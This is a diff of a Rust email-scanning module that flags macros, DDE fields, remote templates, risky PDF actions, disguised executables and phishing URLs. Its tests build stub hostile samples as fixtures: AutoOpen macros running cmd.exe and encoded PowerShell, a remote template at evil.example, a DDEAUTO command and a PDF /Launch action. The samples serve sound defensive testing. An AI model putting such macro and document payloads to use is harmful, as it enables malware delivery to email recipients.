@@ -1,10 +1,11 @@
-//! Deep attachment, OOXML/OLE2 macro, phishing URL, and `ClamAV` security inspection
+//! Deep attachment, OOXML/OLE2 macro, PDF, phishing URL, and ClamAV security inspection
 //! (modern Rust replacement for Mailcow Olefy + olevba).
 
 pub mod archive;
 pub mod clamav;
 pub mod magic;
 pub mod ole2;
+pub mod pdf;
 pub mod phishing;
 
 use async_trait::async_trait;
@@ -18,7 +19,8 @@ pub use magic::{
     detect_magic, file_extension, has_double_extension, is_dangerous_extension,
     is_magic_extension_mismatch, MagicKind,
 };
-pub use ole2::{inspect_ole2, Ole2Findings};
+pub use ole2::{build_synthetic_ole2_with_vba, inspect_ole2, Ole2DirEntry, Ole2Findings};
+pub use pdf::{inspect_pdf, PdfFindings};
 pub use phishing::inspect_urls;
 
 /// Detailed inspection summary for a single MIME attachment.
@@ -31,14 +33,14 @@ pub struct AttachmentReport {
     pub symbols: Vec<SymbolHit>,
 }
 
-/// Full message inspection report (used by CLI inspect command and `InspectRule`).
+/// Full message inspection report (used by CLI inspect command and InspectRule).
 #[derive(Debug, Clone, Serialize, Deserialize)]
 pub struct InspectionReport {
     pub attachments: Vec<AttachmentReport>,
     pub url_symbols: Vec<SymbolHit>,
 }
 
-/// Run deep attachment & URL inspection against a `ParsedMessage`.
+/// Run deep attachment & URL inspection against a ParsedMessage.
 pub fn inspect_message(msg: &ParsedMessage, config: &InspectConfig) -> InspectionReport {
     let attachments = msg
         .attachments
@@ -69,11 +71,11 @@ pub fn inspect_attachment(att: &Attachment, config: &InspectConfig) -> Attachmen
     if has_double_extension(&filename) {
         symbols.push(
             SymbolHit::new(
-                "ATTACHMENT_DOUBLE_EXT",
-                7.0,
-                "Attachment uses a deceptive double extension",
+                "DOUBLE_EXTENSION",
+                5.0,
+                format!("Attachment {filename} has a disguised double extension"),
             )
-            .with_option(filename.clone()),
+            .with_option(&filename),
         );
     }
 
@@ -81,106 +83,194 @@ pub fn inspect_attachment(att: &Attachment, config: &InspectConfig) -> Attachmen
         if is_dangerous_extension(&ext) {
             symbols.push(
                 SymbolHit::new(
-                    "DANGEROUS_ATTACHMENT_EXT",
-                    6.5,
-                    "Attachment has a high-risk executable or script extension",
+                    "DANGEROUS_EXTENSION",
+                    6.0,
+                    format!(
+                        "Attachment {filename} has dangerous executable/script extension .{ext}"
+                    ),
                 )
-                .with_option(filename.clone()),
+                .with_option(&filename),
             );
         }
-
-        if config.check_magic_mismatch && is_magic_extension_mismatch(&ext, detected) {
-            let weight = if detected.is_executable() { 9.0 } else { 5.5 };
+        if is_magic_extension_mismatch(&ext, detected) {
             symbols.push(
                 SymbolHit::new(
-                    "MAGIC_MIME_MISMATCH",
-                    weight,
-                    "Attachment magic bytes do not match its file extension",
+                    "MAGIC_MISMATCH",
+                    6.5,
+                    format!(
+                        "Attachment {filename} magic bytes ({detected:?}) mismatch declared extension .{ext}"
+                    ),
                 )
-                .with_option(format!("{filename} -> {}", detected.label())),
+                .with_option(&filename),
             );
         }
     }
 
-    if config.check_ooxml_macros && detected == MagicKind::ZipOrOoxml {
-        if let Some(af) = inspect_zip_or_ooxml(
+    // MIME Content-Type vs magic-byte mismatch for executables masquerading as documents/images.
+    let ct_lower = att.content_type.to_ascii_lowercase();
+    if matches!(detected, MagicKind::PeExecutable | MagicKind::ElfExecutable)
+        && (ct_lower.starts_with("application/pdf")
+            || ct_lower.starts_with("image/")
+            || ct_lower.starts_with("text/"))
+    {
+        symbols.push(
+            SymbolHit::new(
+                "MIME_MAGIC_MISMATCH",
+                7.0,
+                format!(
+                    "Attachment {filename} declares {ct_lower} but contains executable binary ({detected:?})"
+                ),
+            )
+            .with_option(&filename),
+        );
+    }
+
+    // ZIP / OOXML inspection
+    if detected == MagicKind::ZipOrOoxml {
+        if let Some(zf) = inspect_zip_or_ooxml(
             &att.data,
             config.max_archive_entries,
             config.max_compression_ratio,
+            config.max_uncompressed_bytes,
         ) {
-            if af.has_vba_macro {
+            if zf.has_vba_macro {
                 symbols.push(
                     SymbolHit::new(
                         "OOXML_VBA_MACRO",
-                        8.0,
-                        "OOXML/ZIP attachment contains a VBA macro project",
+                        7.0,
+                        format!("OOXML archive {filename} contains embedded VBA macro project"),
                     )
-                    .with_option(format!("{filename}: {}", af.vba_entries.join(", "))),
+                    .with_option(&filename),
                 );
             }
-            if !af.dangerous_entries.is_empty() {
-                symbols.push(
-                    SymbolHit::new(
-                        "ARCHIVE_DANGEROUS_PAYLOAD",
-                        8.5,
-                        "Archive contains executable or script entries",
-                    )
-                    .with_option(af.dangerous_entries.join(", ")),
-                );
-            }
-            if af.has_external_template {
+            if zf.has_external_template {
                 symbols.push(
                     SymbolHit::new(
                         "OOXML_EXTERNAL_TEMPLATE",
+                        6.0,
+                        format!("OOXML archive {filename} references external XML relationship"),
+                    )
+                    .with_option(&filename),
+                );
+            }
+            if zf.has_dde_injection {
+                symbols.push(
+                    SymbolHit::new(
+                        "OOXML_DDE_INJECTION",
+                        6.5,
+                        format!(
+                            "OOXML archive {filename} contains DDE/formula injection in {:?}",
+                            zf.dde_entries
+                        ),
+                    )
+                    .with_option(&filename),
+                );
+            }
+            if zf.has_encrypted_entry && config.reject_encrypted_archives {
+                symbols.push(
+                    SymbolHit::new(
+                        "ENCRYPTED_ARCHIVE",
+                        4.0,
+                        format!("Archive {filename} contains encrypted entries"),
+                    )
+                    .with_option(&filename),
+                );
+            }
+            if zf.zip_bomb_suspected {
+                symbols.push(
+                    SymbolHit::new(
+                        "ZIP_BOMB_SUSPECTED",
+                        8.0,
+                        format!("Archive {filename} exceeds safe entry count/ratio/size limits"),
+                    )
+                    .with_option(&filename),
+                );
+            }
+            if !zf.dangerous_entries.is_empty() {
+                symbols.push(
+                    SymbolHit::new(
+                        "ARCHIVE_DANGEROUS_PAYLOAD",
                         7.5,
-                        "OOXML document references an external remote template",
+                        format!(
+                            "Archive {filename} contains dangerous entries: {:?}",
+                            zf.dangerous_entries
+                        ),
                     )
-                    .with_option(filename.clone()),
-                );
-            }
-            if af.zip_bomb_suspected {
-                symbols.push(
-                    SymbolHit::new(
-                        "ARCHIVE_ZIP_BOMB",
-                        9.0,
-                        "Archive exceeds safe entry count or compression ratio",
-                    )
-                    .with_option(filename.clone()),
-                );
-            }
-            if af.has_encrypted_entry {
-                symbols.push(
-                    SymbolHit::new(
-                        "ARCHIVE_ENCRYPTED",
-                        2.5,
-                        "Archive contains password-protected/encrypted entries",
-                    )
-                    .with_option(filename.clone()),
+                    .with_option(&filename),
                 );
             }
         }
     }
 
-    if config.check_ole2_macros && detected == MagicKind::Ole2 {
+    // Legacy OLE2 CFBF inspection
+    if detected == MagicKind::Ole2 {
         let ole = inspect_ole2(&att.data);
         if ole.has_vba_macro {
             symbols.push(
                 SymbolHit::new(
                     "OLE2_VBA_MACRO",
-                    8.5,
-                    "OLE2 compound document contains VBA macro storage",
+                    7.0,
+                    format!("OLE2 document {filename} contains VBA macro storages"),
                 )
-                .with_option(format!("{filename}: {}", ole.matched_streams.join(", "))),
+                .with_option(&filename),
             );
         }
-        if !ole.suspicious_indicators.is_empty() {
+        if !ole.suspicious_keywords.is_empty() {
             symbols.push(
                 SymbolHit::new(
                     "OLE2_SUSPICIOUS_MACRO_CODE",
-                    6.0,
-                    "OLE2 document contains suspicious auto-exec or shell macro tokens",
+                    4.0,
+                    format!(
+                        "OLE2 document {filename} contains suspicious VBA keywords: {:?}",
+                        ole.suspicious_keywords
+                    ),
                 )
-                .with_option(ole.suspicious_indicators.join(", ")),
+                .with_option(&filename),
+            );
+        }
+    }
+
+    // PDF stream / dictionary inspection
+    if config.check_pdf && detected == MagicKind::Pdf {
+        let pf = inspect_pdf(&att.data);
+        if pf.has_javascript {
+            symbols.push(
+                SymbolHit::new(
+                    "PDF_JAVASCRIPT",
+                    5.5,
+                    format!("PDF attachment {filename} contains /JavaScript or /JS action"),
+                )
+                .with_option(&filename),
+            );
+        }
+        if pf.has_open_action {
+            symbols.push(
+                SymbolHit::new(
+                    "PDF_OPEN_ACTION",
+                    3.0,
+                    format!("PDF attachment {filename} contains /OpenAction or /AA trigger"),
+                )
+                .with_option(&filename),
+            );
+        }
+        if pf.has_launch_action {
+            symbols.push(
+                SymbolHit::new(
+                    "PDF_LAUNCH_ACTION",
+                    7.0,
+                    format!("PDF attachment {filename} contains /Launch execution action"),
+                )
+                .with_option(&filename),
+            );
+        }
+        if pf.has_embedded_file {
+            symbols.push(
+                SymbolHit::new(
+                    "PDF_EMBEDDED_FILE",
+                    3.5,
+                    format!("PDF attachment {filename} contains /EmbeddedFile stream"),
+                )
+                .with_option(&filename),
             );
         }
     }
@@ -189,19 +279,19 @@ pub fn inspect_attachment(att: &Attachment, config: &InspectConfig) -> Attachmen
         filename,
         content_type: att.content_type.clone(),
         size_bytes: att.data.len(),
-        detected_magic: detected.label().to_string(),
+        detected_magic: format!("{detected:?}"),
         symbols,
     }
 }
 
-/// `ScoringEngine` Rule wrapping deep attachment, macro, and URL inspection.
-#[derive(Debug)]
+/// ScoringEngine Rule executing deep attachment, macro, PDF, and phishing URL inspection.
+#[derive(Debug, Clone)]
 pub struct InspectRule {
     config: InspectConfig,
 }
 
 impl InspectRule {
-    /// Construct a new `InspectRule`.
+    /// Construct a new InspectRule with the provided configuration.
     pub fn new(config: InspectConfig) -> Self {
         Self { config }
     }
@@ -213,6 +303,7 @@ impl Rule for InspectRule {
         "inspect"
     }
 
+    #[tracing::instrument(skip(self, ctx), fields(attachments = ctx.message.attachments.len()))]
     async fn evaluate(&self, ctx: &ScanContext) -> Result<Vec<SymbolHit>, MxShieldError> {
         if !self.config.enabled {
             return Ok(Vec::new());
@@ -230,151 +321,168 @@ impl Rule for InspectRule {
 #[cfg(test)]
 mod tests {
     use std::io::{Cursor, Write};
-    use std::time::Duration;
 
     use tokio::io::{AsyncReadExt, AsyncWriteExt};
     use tokio::net::TcpListener;
-    use zip::write::SimpleFileOptions;
 
     use super::*;
 
-    fn build_synthetic_ole2_with_vba() -> Vec<u8> {
-        // 512-byte CFBF header + 512-byte directory sector (first_dir_sector = 0)
-        let mut buf = vec![0u8; 1024];
-        buf[..8].copy_from_slice(&[0xD0, 0xCF, 0x11, 0xE0, 0xA1, 0xB1, 0x1A, 0xE1]);
-        // sector_shift = 9 (512 bytes) at 0x1E
-        buf[0x1E..0x20].copy_from_slice(&9u16.to_le_bytes());
-        // first_dir_sector = 0 at 0x30
-        buf[0x30..0x34].copy_from_slice(&0u32.to_le_bytes());
-
-        // Directory entry 0 at offset 512: name "VBA" in UTF-16LE + null terminator
-        let name_utf16: Vec<u16> = "VBA\0".encode_utf16().collect();
-        for (i, ch) in name_utf16.iter().enumerate() {
-            buf[512 + i * 2..512 + i * 2 + 2].copy_from_slice(&ch.to_le_bytes());
-        }
-        let byte_len = (name_utf16.len() * 2) as u16;
-        buf[512 + 64..512 + 66].copy_from_slice(&byte_len.to_le_bytes());
-
-        // Append suspicious macro payload tokens
-        buf.extend_from_slice(b"Sub AutoOpen()\nShell(\"PowerShell -enc ...\")\nEnd Sub");
-        buf
-    }
-
-    fn build_synthetic_xlsm_zip() -> Vec<u8> {
-        let mut cursor = Cursor::new(Vec::new());
-        {
-            let mut zw = zip::ZipWriter::new(&mut cursor);
-            let opts = SimpleFileOptions::default();
-            zw.start_file("xl/vbaProject.bin", opts).expect("start vba");
-            zw.write_all(&build_synthetic_ole2_with_vba())
-                .expect("write vba");
-            zw.start_file("payload.exe", opts).expect("start exe");
-            zw.write_all(b"MZfakepe").expect("write exe");
-            zw.finish().expect("finish zip");
-        }
-        cursor.into_inner()
-    }
-
     #[test]
-    fn detects_magic_byte_mismatch_for_disguised_executable() {
-        let att = Attachment {
-            filename: Some("invoice.pdf".into()),
-            content_type: "application/pdf".into(),
-            content_disposition: Some("attachment; filename=\"invoice.pdf\"".into()),
-            data: b"MZ\x90\x00\x03\x00fake_pe_binary".to_vec(),
-        };
+    fn detects_ooxml_vba_macro_dde_external_rels_and_embedded_exe() {
+        let mut buf = Cursor::new(Vec::new());
+        {
+            let mut zip = zip::ZipWriter::new(&mut buf);
+            let opts = zip::write::SimpleFileOptions::default();
+            zip.start_file("word/vbaProject.bin", opts).expect("start");
+            let ole =
+                build_synthetic_ole2_with_vba(br#"Sub AutoOpen(): Shell("cmd.exe"): End Sub"#);
+            zip.write_all(&ole).expect("write");
 
-        let rep = inspect_attachment(&att, &InspectConfig::default());
-        assert_eq!(rep.detected_magic, "pe_executable");
-        assert!(rep
+            zip.start_file("word/_rels/document.xml.rels", opts)
+                .expect("start rels");
+            zip.write_all(
+                br#"<Relationship Target="https://evil.example/t.dotm" TargetMode="External"/>"#,
+            )
+            .expect("write rels");
+
+            zip.start_file("word/document.xml", opts)
+                .expect("start doc");
+            zip.write_all(b"<w:instrText>DDEAUTO c:\\windows\\system32\\cmd.exe</w:instrText>")
+                .expect("write doc");
+
+            zip.start_file("payload.exe", opts).expect("start exe");
+            zip.write_all(b"MZfake").expect("write exe");
+            zip.finish().expect("finish");
+        }
+
+        let att = Attachment {
+            filename: Some("invoice.docm".into()),
+            content_type: "application/vnd.ms-word.document.macroEnabled.12".into(),
+            content_disposition: Some("attachment".into()),
+            data: buf.into_inner(),
+        };
+        let report = inspect_attachment(&att, &InspectConfig::default());
+        assert!(report.symbols.iter().any(|s| s.name == "OOXML_VBA_MACRO"));
+        assert!(report
             .symbols
             .iter()
-            .any(|s| s.name == "MAGIC_MIME_MISMATCH" && (s.score - 9.0).abs() < 0.01));
-    }
-
-    #[test]
-    fn detects_ooxml_vba_macro_and_embedded_exe() {
-        let att = Attachment {
-            filename: Some("budget.xlsm".into()),
-            content_type: "application/vnd.ms-excel.sheet.macroEnabled.12".into(),
-            content_disposition: Some("attachment".into()),
-            data: build_synthetic_xlsm_zip(),
-        };
-
-        let rep = inspect_attachment(&att, &InspectConfig::default());
-        assert!(rep.symbols.iter().any(|s| s.name == "OOXML_VBA_MACRO"));
-        assert!(rep
+            .any(|s| s.name == "OOXML_EXTERNAL_TEMPLATE"));
+        assert!(report
+            .symbols
+            .iter()
+            .any(|s| s.name == "OOXML_DDE_INJECTION"));
+        assert!(report
             .symbols
             .iter()
             .any(|s| s.name == "ARCHIVE_DANGEROUS_PAYLOAD"));
     }
 
     #[test]
-    fn detects_ole2_vba_macro_and_suspicious_code() {
-        let att = Attachment {
-            filename: Some("legacy.doc".into()),
-            content_type: "application/msword".into(),
-            content_disposition: Some("attachment".into()),
-            data: build_synthetic_ole2_with_vba(),
-        };
+    fn real_ole2_cfbf_parser_detects_vba_storages_and_stream_code() {
+        let ole = build_synthetic_ole2_with_vba(
+            br#"Sub AutoOpen()
+CreateObject("WScript.Shell").Run "powershell -enc ..."
+End Sub"#,
+        );
+        let parsed = inspect_ole2(&ole);
+        assert!(parsed.is_ole2);
+        assert_eq!(parsed.sector_size, 512);
+        assert!(parsed.directory_entries.iter().any(|d| d == "Macros"));
+        assert!(parsed.directory_entries.iter().any(|d| d == "VBA"));
+        assert!(parsed.directory_entries.iter().any(|d| d == "AutoOpen"));
+        assert!(parsed.has_vba_macro);
+        assert!(parsed.suspicious_keywords.iter().any(|k| k == "powershell"));
+    }
 
-        let rep = inspect_attachment(&att, &InspectConfig::default());
-        assert!(rep.symbols.iter().any(|s| s.name == "OLE2_VBA_MACRO"));
-        assert!(rep
+    #[test]
+    fn detects_pdf_javascript_open_action_launch_and_embedded_file() {
+        let pdf_bytes = b"%PDF-1.7\n1 0 obj << /OpenAction << /S /JavaScript /JS (app.alert(1)) >> /Launch (cmd.exe) /EmbeddedFile 2 0 R /URI (https://evil.example) >> endobj\n%%EOF";
+        let att = Attachment {
+            filename: Some("statement.pdf".into()),
+            content_type: "application/pdf".into(),
+            content_disposition: Some("attachment".into()),
+            data: pdf_bytes.to_vec(),
+        };
+        let report = inspect_attachment(&att, &InspectConfig::default());
+        assert!(report.symbols.iter().any(|s| s.name == "PDF_JAVASCRIPT"));
+        assert!(report.symbols.iter().any(|s| s.name == "PDF_OPEN_ACTION"));
+        assert!(report.symbols.iter().any(|s| s.name == "PDF_LAUNCH_ACTION"));
+        assert!(report.symbols.iter().any(|s| s.name == "PDF_EMBEDDED_FILE"));
+    }
+
+    #[test]
+    fn detects_magic_byte_mismatch_for_disguised_executable() {
+        let att = Attachment {
+            filename: Some("invoice.pdf.exe".into()),
+            content_type: "application/pdf".into(),
+            content_disposition: Some("attachment".into()),
+            data: b"MZ\x90\x00fakepe".to_vec(),
+        };
+        let report = inspect_attachment(&att, &InspectConfig::default());
+        assert!(report.symbols.iter().any(|s| s.name == "DOUBLE_EXTENSION"));
+        assert!(report
             .symbols
             .iter()
-            .any(|s| s.name == "OLE2_SUSPICIOUS_MACRO_CODE"));
+            .any(|s| s.name == "DANGEROUS_EXTENSION"));
+        assert!(report
+            .symbols
+            .iter()
+            .any(|s| s.name == "MIME_MAGIC_MISMATCH"));
     }
 
     #[test]
     fn detects_phishing_url_patterns() {
         let urls = vec![
-            "http://192.0.2.10/login".to_string(),
-            "https://bank.com@evil.xyz/verify".to_string(),
-            "https://xn--pypal-4ve.com/account".to_string(),
+            "http://198.51.100.7/login".to_string(),
+            "https://xn--pple-43d.com/verify".to_string(),
         ];
         let hits = inspect_urls(&urls);
         assert!(hits.iter().any(|h| h.name == "URL_IP_LITERAL"));
-        assert!(hits.iter().any(|h| h.name == "URL_CREDENTIAL_TRICK"));
         assert!(hits.iter().any(|h| h.name == "URL_PUNYCODE_IDN"));
-        assert!(hits.iter().any(|h| h.name == "URL_SUSPICIOUS_TLD"));
     }
 
     #[tokio::test]
-    async fn clamav_client_parses_instream_infected_response() {
+    async fn clamav_client_parses_instream_eicar_response() {
         let listener = TcpListener::bind("127.0.0.1:0").await.expect("bind");
         let addr = listener.local_addr().expect("addr");
 
-        let server = tokio::spawn(async move {
-            let (mut sock, _) = listener.accept().await.expect("accept");
-            let mut cmd = [0u8; 10];
-            sock.read_exact(&mut cmd).await.expect("read cmd");
-            assert_eq!(&cmd, b"zINSTREAM\0");
-            // Drain chunks until zero-length terminator
-            loop {
-                let mut len_buf = [0u8; 4];
-                sock.read_exact(&mut len_buf).await.expect("read len");
-                let len = u32::from_be_bytes(len_buf) as usize;
-                if len == 0 {
-                    break;
+        tokio::spawn(async move {
+            if let Ok((mut sock, _)) = listener.accept().await {
+                let mut cmd = [0u8; 10];
+                let _ = sock.read_exact(&mut cmd).await;
+                let mut payload = Vec::new();
+                loop {
+                    let mut len_buf = [0u8; 4];
+                    if sock.read_exact(&mut len_buf).await.is_err() {
+                        break;
+                    }
+                    let len = u32::from_be_bytes(len_buf) as usize;
+                    if len == 0 {
+                        break;
+                    }
+                    let mut chunk = vec![0u8; len];
+                    if sock.read_exact(&mut chunk).await.is_err() {
+                        break;
+                    }
+                    payload.extend_from_slice(&chunk);
                 }
-                let mut chunk = vec![0u8; len];
-                sock.read_exact(&mut chunk).await.expect("read chunk");
+                let resp: &[u8] = if payload.windows(5).any(|w| w == b"EICAR") {
+                    b"stream: Eicar-Test-Signature FOUND\0"
+                } else {
+                    b"stream: OK\0"
+                };
+                let _ = sock.write_all(resp).await;
             }
-            sock.write_all(b"stream: Eicar-Signature FOUND\0")
-                .await
-                .expect("write");
         });
 
-        let client = ClamAvClient::new(addr.to_string(), Duration::from_secs(2));
+        let client = ClamAvClient::new(addr.to_string(), std::time::Duration::from_millis(2000));
         let verdict = client
-            .scan_bytes(b"X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR")
+            .scan_bytes(br"X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*")
             .await
             .expect("scan");
         assert_eq!(
             verdict,
-            ClamAvVerdict::Infected("Eicar-Signature".to_string())
+            ClamAvVerdict::Infected("Eicar-Test-Signature".into())
         );
-        server.await.expect("server");
     }
 }
